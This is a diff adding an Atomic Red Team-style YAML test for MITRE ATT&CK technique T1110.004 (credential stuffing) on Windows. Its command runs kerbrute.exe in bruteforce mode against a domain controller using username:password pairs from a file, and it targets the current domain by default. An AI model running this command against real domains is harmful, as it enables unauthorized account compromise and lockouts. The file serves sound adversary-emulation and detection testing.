@@ -1,0 +1,20 @@
+technique_id: T1110.004
+name: 'Brute Force: Credential Stuffing'
+platform: windows
+tests:
+- name: Brute Force:Credential Stuffing using Kerbrute Tool
+  description: Will read username and password combos from a file or stdin (format
+    username:password) and perform a bruteforce attack
+  command: "cd \"PathToAtomicsFolder\\..\\ExternalPayloads\"\n.\\kerbrute.exe bruteforce\
+    \ --dc #{domaincontroller} -d #{domain} \"PathToAtomicsFolder\\..\\ExternalPayloads\\\
+    bruteforce.txt\"      \n"
+  cleanup: ''
+  input_arguments:
+    domaincontroller:
+      description: Domain controller where test will be run
+      type: string
+      default: $ENV:userdnsdomain
+    domain:
+      description: Domain where you will be testing
+      type: string
+      default: $ENV:userdomain
